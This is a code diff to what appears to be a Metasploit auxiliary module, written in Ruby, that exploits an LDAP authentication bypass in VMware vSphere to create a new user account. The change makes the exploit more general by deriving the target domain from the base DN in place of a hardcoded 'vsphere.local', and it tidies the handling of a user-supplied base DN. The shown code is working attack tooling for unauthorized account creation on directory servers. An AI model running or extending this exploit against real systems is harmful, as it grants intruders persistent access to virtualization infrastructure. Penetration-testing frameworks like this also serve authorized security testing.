@@ -73,6 +73,11 @@ class MetasploitModule < Msf::Auxiliary
     @base_dn ||= 'dc=vsphere,dc=local'
   end
 
+  def domain
+    dcs = base_dn.scan(/(?:^|,)\s*dc\s*=\s*([^,]+)/i).flatten.map(&:strip).reject(&:empty?)
+    dcs.empty? ? 'vsphere.local' : dcs.join('.')
+  end
+
   def user_dn
     "cn=#{new_username},cn=Users,#{base_dn}"
   end
@@ -92,11 +97,12 @@ class MetasploitModule < Msf::Auxiliary
 
     return unless checkcode == Exploit::CheckCode::Vulnerable
 
-    if (@base_dn = datastore['BASE_DN'])
+    if datastore['BASE_DN'].present?
+      @base_dn = datastore['BASE_DN'].strip
       print_status("User-specified base DN: #{base_dn}")
     else
       # HACK: We stashed the detected base DN in the CheckCode's reason
-      @base_dn = checkcode.reason
+      @base_dn = checkcode.reason.presence
     end
 
     ldap_connect do |ldap|
@@ -115,7 +121,7 @@ class MetasploitModule < Msf::Auxiliary
 
   # This will always return false, since the creds are invalid
   def auth_bypass(ldap)
-    # when datastore['BIND_DN'] has been provided in options,
+    # when datastore['LDAPUsername'] has been provided in options,
     # ldap_connect has already made a bind for us.
     return if datastore['LDAPUsername'] && ldap.bind
 
@@ -130,10 +136,10 @@ class MetasploitModule < Msf::Auxiliary
     user_info = {
       'objectClass' => %w[top person organizationalPerson user],
       'cn' => new_username,
-      'sn' => 'vsphere.local',
+      'sn' => domain.downcase,
       'givenName' => new_username,
       'sAMAccountName' => new_username,
-      'userPrincipalName' => "#{new_username}@VSPHERE.LOCAL",
+      'userPrincipalName' => "#{new_username}@#{domain.upcase}",
       'uid' => new_username,
       'userPassword' => new_password
     }
